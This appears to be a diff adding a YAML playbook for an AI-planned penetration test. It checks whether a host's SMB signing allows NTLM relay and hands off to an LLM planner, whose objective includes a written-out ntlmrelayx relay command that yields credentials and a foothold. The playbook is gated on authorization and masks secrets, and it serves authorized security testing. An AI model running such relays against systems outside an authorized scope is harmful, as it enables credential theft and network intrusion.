@@ -1,0 +1,86 @@
+id: ad-smb-relay
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "SMB relay readiness against authorized {host} for relay target {relay_target}. netexec reads the SMB signing posture once; ntlmrelayx presence is reported but no listener is started, because a live relay depends on a coercion primitive, an interface choice and a bounded window that the planner must justify. No credential handle and no hash is read, and every printed line is masked. When the target permits relay, the planner handoff names the exact bounded ntlmrelayx command, the interface {interface}, and the inverse (terminate the listener)."
+vars:
+  - relay_target
+  - interface
+noise: 5
+entry: none
+produces:
+  - creds
+  - foothold
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - relay-target-reachable
+  - smb-signing-checked
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash nxc netexec impacket-ntlmrelayx ntlmrelayx.py nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v nxc >/dev/null 2>&1 && ! command -v netexec >/dev/null 2>&1 && ! command -v impacket-ntlmrelayx >/dev/null 2>&1 && ! command -v ntlmrelayx.py >/dev/null 2>&1; then
+          echo "skip=ad-smb-relay missing=netexec,ntlmrelayx"
+          exit 0
+        fi
+      guard_tools: "bash nxc netexec impacket-ntlmrelayx ntlmrelayx.py nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        nx=""
+        for c in nxc netexec; do
+          command -v "$c" >/dev/null 2>&1 && { nx=$c; break; }
+        done
+        if [ -n "$nx" ]; then
+          out=$(timeout 45 "$nx" smb "{host}" 2>&1)
+          printf '%s\n' "$out" | mask_secret | grep -iE 'signing|smbv1|status' | head -n 20
+          if printf '%s' "$out" | grep -qiE 'signing:[[:space:]]*(false|disabled)'; then
+            echo "smb_signing=unsigned relayable=yes"
+          else
+            echo "smb_signing=signed-or-unknown relayable=check"
+          fi
+        else
+          echo "netexec=absent smb_signing=skipped"
+        fi
+        relay=""
+        for c in impacket-ntlmrelayx ntlmrelayx.py; do
+          command -v "$c" >/dev/null 2>&1 && { relay=$c; break; }
+        done
+        if [ -n "$relay" ]; then
+          echo "ntlmrelayx=present relay=deferred"
+        else
+          echo "ntlmrelayx=absent relay=skipped"
+        fi
+        echo "smb_relay_done=max_attempts=1 delay_seconds=5 relay_target={relay_target}"
+      max_attempts: 1
+      delay_seconds: 5
+    needs_llm: false
+    timeout_seconds: 90
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the SMB signing posture for {host} and decide whether a bounded relay against {relay_target} over {interface} is in scope. If relayable=yes, run at most one listener (`ntlmrelayx.py -tf <relay-targets> -smb2support -t smb://{relay_target}`) for a capped window, record the terminate-listener inverse first, and never print a captured hash. If relayable=check or no, schedule a signing/coercion validation instead of a relay.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
